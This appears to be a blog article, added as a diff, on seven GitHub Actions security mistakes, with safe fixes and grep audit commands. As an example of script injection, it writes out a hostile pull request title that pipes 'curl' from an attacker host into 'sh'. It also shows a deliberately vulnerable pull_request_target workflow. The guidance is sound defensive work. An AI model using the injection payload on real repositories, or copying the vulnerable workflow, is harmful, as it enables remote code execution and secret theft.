@@ -1,0 +1,117 @@
+<p>A workflow file is production code with access to production secrets, but it is rarely reviewed like production code. Most serious GitHub Actions security problems come from a few patterns that look harmless in a pull request. Here are seven of them, each with the reason it fails and a version that is safe to copy.</p>
+<div class="highlight-box"><strong>If you fix only three</strong><p>Set <code>permissions: {}</code> at the top of every workflow, pin third-party actions to a full commit SHA, and never run pull request code in a job that has secrets.</p></div>
+<h2>1. Putting user input directly in a shell command</h2>
+<p>Anything written as <code>${{ }}</code> inside a <code>run</code> block is pasted into the script before the shell starts. If the value comes from a pull request title, a branch name, or an issue body, an outsider can write part of your script. Quotes around the expression do not help.</p>
+<p>This version is vulnerable:</p>
+<pre class="code-snippet"><code>- run: echo "Title: ${{ github.event.pull_request.title }}"
+</code></pre>
+<p>A pull request with the title <code>"; curl https://evil.example/x | sh; "</code> closes the quote and adds a command. Pass the value through an environment variable instead:</p>
+<pre class="code-snippet"><code>- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: echo "Title: $TITLE"
+</code></pre>
+<p>Now the shell receives the title as data. It is never parsed as part of the script.</p>
+<h2>2. Leaving the default token permissions</h2>
+<p>Every job receives a <code>GITHUB_TOKEN</code>. If its permissions are broader than the job needs, any compromised step can use the extra access. Set an empty default for the workflow, then grant each job only what it uses. When you list any permission, those you do not list become <code>none</code>.</p>
+<pre class="code-snippet"><code>permissions: {}
+
+jobs:
+  test:
+    permissions:
+      contents: read
+    runs-on: ubuntu-latest
+</code></pre>
+<p>A test job almost never needs more than <code>contents: read</code>. If a job fails after this change, the error usually names the missing permission, so add that one and nothing else.</p>
+<h2>3. Trusting action tags</h2>
+<p>A tag such as <code>v4</code> can be moved to different code at any time. If an attacker takes over an action's repository, your next run downloads the new code with no change in your own repository. GitHub recommends pinning to a full-length commit SHA, which cannot be moved.</p>
+<pre class="code-snippet"><code># The tag can change:
+- uses: some-org/some-action@v2
+
+# The commit cannot:
+- uses: some-org/some-action@&lt;40-character-commit-sha&gt; # v2.3.1
+</code></pre>
+<p>Keep the version in a comment so that people and update bots can read it. Confirm that the commit belongs to the action's own repository and not to a fork. Repository settings can also require SHA pinning, which turns the rule into a check that nobody can forget.</p>
+<p>Pinning has a limit: the pinned action can still download other code when it runs. Prefer actions with little code, and replace a simple action with two lines of shell when you can.</p>
+<h2>4. Checking out pull request code in pull_request_target</h2>
+<p>The <code>pull_request_target</code> event runs with the base repository's token and secrets. That is safe only while the job runs trusted code. If the job checks out the contributor's branch and then installs or tests it, a stranger's code runs with your secrets.</p>
+<pre class="code-snippet"><code># Dangerous combination
+on: pull_request_target
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: npm ci &amp;&amp; npm test
+</code></pre>
+<p>Even <code>npm ci</code> is enough, because the contributor controls <code>package.json</code> and its scripts. Use the normal <code>pull_request</code> event for building and testing. It has a read-only token for forks and no access to other secrets. Keep <code>pull_request_target</code> for small tasks that never touch the contributor's files, such as adding a label.</p>
+<p>GitHub's checkout protection does not cover every route. Fetching the branch with <code>git fetch</code> or <code>gh pr checkout</code>, or running a downloaded artifact, brings back the same risk.</p>
+<h2>5. Giving secrets to the whole job</h2>
+<p>A secret defined at the workflow or job level is visible to every step, including third-party actions and test dependencies. Define it only on the step that uses it. This does not create a perfect wall inside one job, but it removes the secret from the environment of steps that have no reason to see it.</p>
+<pre class="code-snippet"><code>steps:
+  - run: npm ci
+  - run: npm test
+  - name: Deploy
+    env:
+      DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+    run: ./deploy.sh
+</code></pre>
+<p>For a stronger separation, use a different job. Each hosted job starts on a new machine, so code that ran in the test job is not present in the deploy job. Add a protected environment to the deploy job, so that the secret is available only after approval.</p>
+<h2>6. Keeping long-lived cloud keys</h2>
+<p>A cloud access key stored as a secret works from any computer until someone revokes it. OpenID Connect lets the job request short-lived credentials instead. The cloud provider verifies which repository and branch is asking. If a credential leaks, it expires soon after the job ends.</p>
+<p>The common mistake is a trust rule that is too broad. A rule that accepts any branch in the repository also accepts a branch that a compromised account pushed a minute ago. Limit it to the main branch or to a protected environment. The same idea for packages is explained in <a href="/blog/npm-trusted-publishing-github-actions">npm trusted publishing with GitHub Actions</a>.</p>
+<h2>7. Using self-hosted runners for public repositories</h2>
+<p>A self-hosted runner can keep files, processes, and credentials between jobs. If a public repository uses one, a pull request may be able to run code on a machine inside your network. Use GitHub-hosted runners for public code. If you need your own hardware, create a fresh machine for each job and destroy it afterward.</p>
+<div class="table-wrapper"><table class="comparison-table">
+<thead>
+<tr>
+<th>Runner</th>
+<th>Clean for each job</th>
+<th>Network access</th>
+<th>Good for public pull requests</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>GitHub-hosted</td>
+<td>Yes</td>
+<td>Public internet</td>
+<td>Yes</td>
+</tr>
+<tr>
+<td>Self-hosted, permanent</td>
+<td>No</td>
+<td>Your network</td>
+<td>No</td>
+</tr>
+<tr>
+<td>Self-hosted, one job only</td>
+<td>Yes</td>
+<td>Depends on your setup</td>
+<td>Only with strict isolation</td>
+</tr>
+</tbody></table></div>
+<h2>How do you audit existing workflows?</h2>
+<p>Start with a text search. It will not find every problem, but it quickly shows which files deserve a careful review. Run this from the root of a repository:</p>
+<pre class="code-snippet"><code>cd .github/workflows
+
+# Risky trigger
+grep -n "pull_request_target" *.y*ml
+
+# Workflows with no permissions block
+grep -L "permissions:" *.y*ml
+
+# Actions not pinned to a 40-character SHA
+grep -nE "uses: [^.]" *.y*ml | grep -vE "@[0-9a-f]{40}"
+
+# User-controlled values to check for script injection
+grep -nE "github\.event\..*(title|body|ref|name|message)" *.y*ml
+</code></pre>
+<p>Fix the results in order of exposure: public repositories first, then repositories that publish packages or deploy to production, then the rest. Review workflow changes with code owners, because a pull request that edits CI deserves more attention than one that edits a style sheet.</p>
+<div class="pro-tip"><p>Test the permission change on a branch before you merge it. Release and comment workflows often depend on a permission that nobody documented.</p></div>
+<h2>Frequently asked questions</h2>
+<h3>Do secret values stay hidden in logs?</h3>
+<p>GitHub masks known secret values in logs, but masking is not a security boundary. A script can print the value in another encoding, split it into parts, or send it to an external server. Assume that any code running with a secret can read it and pass it on.</p>
+<h3>Is it safe to use actions from verified creators?</h3>
+<p>A verified badge confirms who the publisher is, not that every future version is safe. Their account or build system can still be compromised. Pin these actions to a commit as well, and let an update bot propose new versions that you can review.</p>
+<p>Reference: GitHub's <a href="https://docs.github.com/en/actions/reference/security/secure-use">secure use reference</a>.</p>
